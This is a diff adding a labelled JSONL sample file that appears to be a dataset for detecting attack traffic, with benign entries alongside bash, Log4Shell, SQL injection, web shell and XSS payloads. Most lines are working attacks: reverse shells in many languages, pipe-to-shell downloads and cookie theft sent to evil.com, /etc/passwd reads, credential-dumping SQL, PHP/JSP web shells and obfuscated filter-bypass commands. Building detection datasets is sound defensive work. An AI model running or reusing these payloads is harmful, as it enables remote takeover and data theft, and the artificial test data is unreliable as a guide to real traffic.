@@ -1,0 +1,127 @@
+{"id": "bash-001.txt", "label": "bash", "feature": "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1"}
+{"id": "bash-002.txt", "label": "bash", "feature": "curl http://evil.com/s.sh | bash"}
+{"id": "bash-003.txt", "label": "bash", "feature": "wget -qO- http://evil.com/x | sh"}
+{"id": "bash-004.txt", "label": "bash", "feature": "nc -e /bin/sh 10.0.0.1 4444"}
+{"id": "bash-005.txt", "label": "bash", "feature": "rm -rf /var/www/html/*"}
+{"id": "bash-006.txt", "label": "bash", "feature": "cat /etc/passwd"}
+{"id": "bash-007.txt", "label": "bash", "feature": "chmod +x /tmp/payload && /tmp/payload"}
+{"id": "bash-008.txt", "label": "bash", "feature": "curl -s http://evil.com/beacon -d \"$(id)\""}
+{"id": "bash-009.txt", "label": "bash", "feature": "bash -c 'exec bash -i &>/dev/tcp/1.2.3.4/53 <&1'"}
+{"id": "bash-010.txt", "label": "bash", "feature": "mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.0.0.1 4444 >/tmp/f"}
+{"id": "bash-011.txt", "label": "bash", "feature": "ping -c 4 $(whoami).evil.com"}
+{"id": "bash-012.txt", "label": "bash", "feature": "curl http://evil.com/x.sh -o /tmp/x.sh;bash /tmp/x.sh"}
+{"id": "benign-001.txt", "label": "benign", "feature": "the quick brown fox jumps over the lazy dog"}
+{"id": "benign-002.txt", "label": "benign", "feature": "GET /index.html HTTP/1.1\nHost: example.com\nUser-Agent: Mozilla/5.0\nAccept: text/html"}
+{"id": "benign-003.txt", "label": "benign", "feature": "10.0.0.1 - - [21/Oct/2026:10:00:01 +0800] \"GET /api/users HTTP/1.1\" 200 1234 \"-\" \"curl/7.68\""}
+{"id": "benign-004.txt", "label": "benign", "feature": "{\"name\": \"btab\", \"version\": \"1.1.0\", \"features\": [\"detect\", \"analyze\"]}"}
+{"id": "benign-005.txt", "label": "benign", "feature": "Please choose a category from the dropdown menu below"}
+{"id": "benign-006.txt", "label": "benign", "feature": "function add(a, b) { return a + b; }"}
+{"id": "benign-007.txt", "label": "benign", "feature": "password=MyStr0ng!Pass&remember=true"}
+{"id": "benign-008.txt", "label": "benign", "feature": "echo hello world"}
+{"id": "benign-009.txt", "label": "benign", "feature": "aGVsbG8gd29ybGQ="}
+{"id": "benign-010.txt", "label": "benign", "feature": "<html><body><h1>Welcome</h1><p>Hello, world.</p></body></html>"}
+{"id": "benign-011.txt", "label": "benign", "feature": "export PATH=/usr/local/bin:$PATH"}
+{"id": "benign-012.txt", "label": "benign", "feature": "id=42&name=test&page=1&size=20"}
+{"id": "benign-013.txt", "label": "benign", "feature": "for i in range(10): print(i)"}
+{"id": "benign-014.txt", "label": "benign", "feature": "main.go:15: undefined: someFunc"}
+{"id": "benign-015.txt", "label": "benign", "feature": "Content-Type: application/json\n\n{\"ok\":true}"}
+{"id": "log4j2-001.txt", "label": "log4j2", "feature": "${jndi:ldap://evil.com/a}"}
+{"id": "log4j2-002.txt", "label": "log4j2", "feature": "${jndi:rmi://evil.com:1099/x}"}
+{"id": "log4j2-003.txt", "label": "log4j2", "feature": "${${lower:j}ndi:ldap://evil.com/a}"}
+{"id": "log4j2-004.txt", "label": "log4j2", "feature": "${jndi:dns://evil.com/poc}"}
+{"id": "log4j2-005.txt", "label": "log4j2", "feature": "${jndi:ldap://${hostName}.evil.com/a}"}
+{"id": "log4j2-006.txt", "label": "log4j2", "feature": "${${env:NaN:-j}ndi${env:NaN:-:}${env:NaN:-l}dap${env:NaN:-:}//evil.com/a}"}
+{"id": "log4j2-007.txt", "label": "log4j2", "feature": "${jndi:corba://evil.com/a}"}
+{"id": "log4j2-008.txt", "label": "log4j2", "feature": "${jndi:ldap://127.0.0.1:1389/Exploit}"}
+{"id": "log4j2-009.txt", "label": "log4j2", "feature": "x-${jndi:ldap://evil.com:1389/aa}"}
+{"id": "log4j2-010.txt", "label": "log4j2", "feature": "${jndi:iiop://evil.com/a}"}
+{"id": "sqli-001.txt", "label": "sqli", "feature": "1' OR '1'='1"}
+{"id": "sqli-002.txt", "label": "sqli", "feature": "admin'--"}
+{"id": "sqli-003.txt", "label": "sqli", "feature": "1' UNION SELECT username,password FROM users--"}
+{"id": "sqli-004.txt", "label": "sqli", "feature": "1' AND (SELECT COUNT(*) FROM information_schema.tables)>0--"}
+{"id": "sqli-005.txt", "label": "sqli", "feature": "1' OR SLEEP(5)--"}
+{"id": "sqli-006.txt", "label": "sqli", "feature": "1'; DROP TABLE users;--"}
+{"id": "sqli-007.txt", "label": "sqli", "feature": "1' AND extractvalue(1,concat(0x7e,(select @@version)))--"}
+{"id": "sqli-008.txt", "label": "sqli", "feature": "-1' OR 2+1-1-1=0+0+0+1 --"}
+{"id": "sqli-009.txt", "label": "sqli", "feature": "' OR 1=1 LIMIT 1 --"}
+{"id": "sqli-010.txt", "label": "sqli", "feature": "1' UNION ALL SELECT NULL,NULL,NULL,concat(username,0x3a,password) FROM users--"}
+{"id": "sqli-011.txt", "label": "sqli", "feature": "id=1 AND substring(@@version,1,1)='5'"}
+{"id": "sqli-012.txt", "label": "sqli", "feature": "1' AND 1=db_name()--"}
+{"id": "webshell-001.txt", "label": "webshell", "feature": "<?php eval($_POST['cmd']); ?>"}
+{"id": "webshell-002.txt", "label": "webshell", "feature": "<?php @eval($_REQUEST[1]);?>"}
+{"id": "webshell-003.txt", "label": "webshell", "feature": "<?php system($_GET['c']); ?>"}
+{"id": "webshell-004.txt", "label": "webshell", "feature": "<?php $a=base64_decode('ZXZhbA==');$a($_POST['x']);?>"}
+{"id": "webshell-005.txt", "label": "webshell", "feature": "<?php assert($_POST['x']);?>"}
+{"id": "webshell-006.txt", "label": "webshell", "feature": "<%@ Page Language=\"Jscript\"%><%eval(Request.Item[\"x\"],\"unsafe\");%>"}
+{"id": "webshell-007.txt", "label": "webshell", "feature": "<%Runtime.getRuntime().exec(request.getParameter(\"c\"));%>"}
+{"id": "webshell-008.txt", "label": "webshell", "feature": "<?php passthru($_GET['cmd']);?>"}
+{"id": "webshell-009.txt", "label": "webshell", "feature": "<?php $x=$_POST['a'];$y=$_POST['b'];$x($y);?>"}
+{"id": "webshell-010.txt", "label": "webshell", "feature": "<?php shell_exec('whoami');?>"}
+{"id": "webshell-011.txt", "label": "webshell", "feature": "<?php @preg_replace(\"/a/e\",$_POST['x'],\"a\");?>"}
+{"id": "webshell-012.txt", "label": "webshell", "feature": "GIF89a<?php eval($_POST['x']);?>"}
+{"id": "xss-001.txt", "label": "xss", "feature": "<script>alert(1)</script>"}
+{"id": "xss-002.txt", "label": "xss", "feature": "<img src=x onerror=alert(1)>"}
+{"id": "xss-003.txt", "label": "xss", "feature": "<svg onload=alert(1)>"}
+{"id": "xss-004.txt", "label": "xss", "feature": "javascript:alert(document.cookie)"}
+{"id": "xss-005.txt", "label": "xss", "feature": "\"><script>alert(String.fromCharCode(88,83,83))</script>"}
+{"id": "xss-006.txt", "label": "xss", "feature": "<body onload=alert('xss')>"}
+{"id": "xss-007.txt", "label": "xss", "feature": "<iframe src=javascript:alert(1)>"}
+{"id": "xss-008.txt", "label": "xss", "feature": "<input onfocus=alert(1) autofocus>"}
+{"id": "xss-009.txt", "label": "xss", "feature": "<marquee onstart=alert(1)>x</marquee>"}
+{"id": "xss-010.txt", "label": "xss", "feature": "<script>fetch('//evil.com/'+document.cookie)</script>"}
+{"id": "xss-011.txt", "label": "xss", "feature": "<a href=# onclick=alert(document.domain)>x</a>"}
+{"id": "xss-012.txt", "label": "xss", "feature": "<details open ontoggle=alert(1)>"}
+{"id":"revshgen-bash-i","type":"bash","label":"bash","feature":"/bin/sh -i >& /dev/tcp/10.10.14.8/4444 0>&1"}
+{"id":"revshgen-bash-196","type":"bash","label":"bash","feature":"0<&196;exec 196<>/dev/tcp/10.10.14.8/4444; /bin/sh <&196 >&196 2>&196"}
+{"id":"revshgen-bash-5","type":"bash","label":"bash","feature":"/bin/sh -i 5<> /dev/tcp/10.10.14.8/4444 0<&5 1>&5 2>&5"}
+{"id":"revshgen-bash-udp","type":"bash","label":"bash","feature":"/bin/sh -i >& /dev/udp/10.10.14.8/4444 0>&1"}
+{"id":"revshgen-nc-mkfifo","type":"bash","label":"bash","feature":"rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.10.14.8 4444 >/tmp/f"}
+{"id":"revshgen-nc-e","type":"bash","label":"bash","feature":"nc 10.10.14.8 4444 -e /bin/sh"}
+{"id":"revshgen-nc-exe-e","type":"bash","label":"bash","feature":"nc.exe 10.10.14.8 4444 -e /bin/sh"}
+{"id":"revshgen-busybox-nc-e","type":"bash","label":"bash","feature":"busybox nc 10.10.14.8 4444 -e /bin/sh"}
+{"id":"revshgen-nc-c","type":"bash","label":"bash","feature":"nc -c /bin/sh 10.10.14.8 4444"}
+{"id":"revshgen-ncat-e","type":"bash","label":"bash","feature":"ncat 10.10.14.8 4444 -e /bin/sh"}
+{"id":"revshgen-ncat-exe-e","type":"bash","label":"bash","feature":"ncat.exe 10.10.14.8 4444 -e /bin/sh"}
+{"id":"revshgen-ncat-udp","type":"bash","label":"bash","feature":"rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|ncat -u 10.10.14.8 4444 >/tmp/f"}
+{"id":"revshgen-curl","type":"bash","label":"bash","feature":"C='curl -Ns telnet://10.10.14.8:4444'; $C </dev/null 2>&1 | /bin/sh 2>&1 | $C >/dev/null"}
+{"id":"revshgen-rustcat","type":"bash","label":"bash","feature":"rcat connect -s /bin/sh 10.10.14.8 4444"}
+{"id":"revshgen-openssl","type":"bash","label":"bash","feature":"mkfifo /tmp/s; /bin/sh -i < /tmp/s 2>&1 | openssl s_client -quiet -connect 10.10.14.8:4444 > /tmp/s; rm /tmp/s"}
+{"id":"revshgen-perl","type":"bash","label":"bash","feature":"perl -e 'use Socket;$i=\"10.10.14.8\";$p=4444;socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");exec(\"/bin/sh -i\");};'"}
+{"id":"revshgen-perl-no-sh","type":"bash","label":"bash","feature":"perl -MIO -e '$p=fork;exit,if($p);$c=new IO::Socket::INET(PeerAddr,\"10.10.14.8:4444\");STDIN->fdopen($c,r);$~->fdopen($c,w);system$_ while<>;'"}
+{"id":"revshgen-php-exec","type":"bash","label":"bash","feature":"php -r '$sock=fsockopen(\"10.10.14.8\",4444);exec(\"/bin/sh <&3 >&3 2>&3\");'"}
+{"id":"revshgen-php-shell-exec","type":"bash","label":"bash","feature":"php -r '$sock=fsockopen(\"10.10.14.8\",4444);shell_exec(\"/bin/sh <&3 >&3 2>&3\");'"}
+{"id":"revshgen-php-system","type":"bash","label":"bash","feature":"php -r '$sock=fsockopen(\"10.10.14.8\",4444);system(\"/bin/sh <&3 >&3 2>&3\");'"}
+{"id":"revshgen-php-passthru","type":"bash","label":"bash","feature":"php -r '$sock=fsockopen(\"10.10.14.8\",4444);passthru(\"/bin/sh <&3 >&3 2>&3\");'"}
+{"id":"revshgen-php","type":"bash","label":"bash","feature":"php -r '$sock=fsockopen(\"10.10.14.8\",4444);`/bin/sh <&3 >&3 2>&3`;'"}
+{"id":"revshgen-php-popen","type":"bash","label":"bash","feature":"php -r '$sock=fsockopen(\"10.10.14.8\",4444);popen(\"/bin/sh <&3 >&3 2>&3\", \"r\");'"}
+{"id":"revshgen-php-proc-open","type":"bash","label":"bash","feature":"php -r '$s=fsockopen(\"10.10.14.8\",4444);proc_open(\"/bin/sh\",[$s,$s,$s],$p);'"}
+{"id":"revshgen-python-1","type":"bash","label":"bash","feature":"export RHOST=\"10.10.14.8\";export RPORT=4444;python -c 'import sys,socket,os,pty;s=socket.socket();s.connect((os.getenv(\"RHOST\"),int(os.getenv(\"RPORT\"))));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn(\"/bin/sh\")'"}
+{"id":"revshgen-python-2","type":"bash","label":"bash","feature":"python -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"10.10.14.8\",4444));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);import pty; pty.spawn(\"/bin/sh\")'"}
+{"id":"revshgen-python3-1","type":"bash","label":"bash","feature":"export RHOST=\"10.10.14.8\";export RPORT=4444;python3 -c 'import sys,socket,os,pty;s=socket.socket();s.connect((os.getenv(\"RHOST\"),int(os.getenv(\"RPORT\"))));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn(\"/bin/sh\")'"}
+{"id":"revshgen-python3-2","type":"bash","label":"bash","feature":"python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"10.10.14.8\",4444));os.dup2(s.fileno(),0); os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);import pty; pty.spawn(\"/bin/sh\")'"}
+{"id":"revshgen-python3-shortest","type":"bash","label":"bash","feature":"python3 -c 'import os,pty,socket;s=socket.socket();s.connect((\"10.10.14.8\",4444));[os.dup2(s.fileno(),f)for f in(0,1,2)];pty.spawn(\"/bin/sh\")'"}
+{"id":"revshgen-ruby-1","type":"bash","label":"bash","feature":"ruby -rsocket -e'spawn(\"sh\",[:in,:out,:err]=>TCPSocket.new(\"10.10.14.8\",4444))'"}
+{"id":"revshgen-ruby-no-sh","type":"bash","label":"bash","feature":"ruby -rsocket -e'exit if fork;c=TCPSocket.new(\"10.10.14.8\",\"4444\");loop{c.gets.chomp!;(exit! if $_==\"exit\");($_=~/cd (.+)/i?(Dir.chdir($1)):(IO.popen($_,?r){|io|c.print io.read}))rescue c.puts \"failed: #{$_}\"}'"}
+{"id":"revshgen-socat-1","type":"bash","label":"bash","feature":"socat TCP:10.10.14.8:4444 EXEC:/bin/sh"}
+{"id":"revshgen-socat-2-tty","type":"bash","label":"bash","feature":"socat TCP:10.10.14.8:4444 EXEC:'/bin/sh',pty,stderr,setsid,sigint,sane"}
+{"id":"revshgen-sqlite3-nc-mkfifo","type":"bash","label":"bash","feature":"sqlite3 /dev/null '.shell rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.10.14.8 4444 >/tmp/f'"}
+{"id":"revshgen-telnet","type":"bash","label":"bash","feature":"TF=$(mktemp -u);mkfifo $TF && telnet 10.10.14.8 4444 0<$TF | /bin/sh 1>$TF"}
+{"id":"revshgen-zsh","type":"bash","label":"bash","feature":"zsh -c 'zmodload zsh/net/tcp && ztcp 10.10.14.8 4444 && zsh >&$REPLY 2>&$REPLY 0>&$REPLY'"}
+{"id":"revshgen-lua-1","type":"bash","label":"bash","feature":"lua -e \"require('socket');require('os');t=socket.tcp();t:connect('10.10.14.8','4444');os.execute('/bin/sh -i <&3 >&3 2>&3');\""}
+{"id":"revshgen-lua-2","type":"bash","label":"bash","feature":"lua5.1 -e 'local host, port = \"10.10.14.8\", 4444 local socket = require(\"socket\") local tcp = socket.tcp() local io = require(\"io\") tcp:connect(host, port); while true do local cmd, status, partial = tcp:receive() local f = io.popen(cmd, \"r\") local s = f:read(\"*a\") f:close() tcp:send(s) if status == \"closed\" then break end end tcp:close()'"}
+{"id":"revshgen-golang","type":"bash","label":"bash","feature":"echo 'package main;import\"os/exec\";import\"net\";func main(){c,_:=net.Dial(\"tcp\",\"10.10.14.8:4444\");cmd:=exec.Command(\"/bin/sh\");cmd.Stdin=c;cmd.Stdout=c;cmd.Stderr=c;cmd.Run()}' > /tmp/t.go && go run /tmp/t.go && rm /tmp/t.go"}
+{"id":"revshgen-vlang","type":"bash","label":"bash","feature":"echo 'import os' > /tmp/t.v && echo 'fn main() { os.system(\"nc -e /bin/sh 10.10.14.8 4444 0>&1\") }' >> /tmp/t.v && v run /tmp/t.v && rm /tmp/t.v"}
+{"id":"revshgen-awk","type":"bash","label":"bash","feature":"awk 'BEGIN {s = \"/inet/tcp/0/10.10.14.8/4444\"; while(42) { do{ printf \"shell>\" |& s; s |& getline c; if(c){ while ((c |& getline) > 0) print $0 |& s; close(c); } } while(c != \"exit\") close(s); }}' /dev/null"}
+{"id":"revshgen-crystal-system","type":"bash","label":"bash","feature":"crystal eval 'require \"process\";require \"socket\";c=Socket.tcp(Socket::Family::INET);c.connect(\"10.10.14.8\",4444);loop{m,l=c.receive;p=Process.new(m.rstrip(\"\\n\"),output:Process::Redirect::Pipe,shell:true);c<<p.output.gets_to_end}'"}
+{"id":"revshgen-nc-e-bind","type":"bash","label":"bash","feature":"nc -nlvp 4444 -e /bin/sh"}
+{"id":"revshgen-nc-exe-e-bind","type":"bash","label":"bash","feature":"nc.exe -nlvp 4444 -e cmd"}
+{"id":"revshgen-nc-mkfifo-bind","type":"bash","label":"bash","feature":"rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc -l 0.0.0.0 4444 > /tmp/f"}
+{"id": "cc-bypass-01", "type": "bash", "label": "bash", "feature": "echo \"echo $(echo 'bash -i >& /dev/tcp/10.10.14.8/4444 0>&1' | base64 | base64)|ba''se''6''4 -''d|ba''se''64 -''d|b''a''s''h\" | sed 's/ /${IFS}/g'"}
+{"id": "cc-bypass-02", "type": "bash", "label": "bash", "feature": "(sh)0>/dev/tcp/127.0.0.1/8899"}
+{"id": "cc-bypass-28", "type": "bash", "label": "bash", "feature": "cat${IFS}/etc/passwd"}
+{"id": "cc-bypass-29", "type": "bash", "label": "bash", "feature": "cat$IFS/etc/passwd"}
+{"id": "cc-bypass-30", "type": "bash", "label": "bash", "feature": "IFS=];b=wget]10.10.14.21:53/lol]-P]/tmp;$b"}
+{"id": "cc-bypass-31", "type": "bash", "label": "bash", "feature": "IFS=];b=cat]/etc/passwd;$b"}
+{"id": "cc-bypass-32", "type": "bash", "label": "bash", "feature": "IFS=,;`cat<<<cat,/etc/passwd`"}
+{"id": "cc-bypass-34", "type": "bash", "label": "bash", "feature": "X=$'cat\\x20/etc/passwd'&&$X"}
+{"id": "cc-bypass-54", "type": "bash", "label": "bash", "feature": "1%0a`curl http://attacker.com`"}
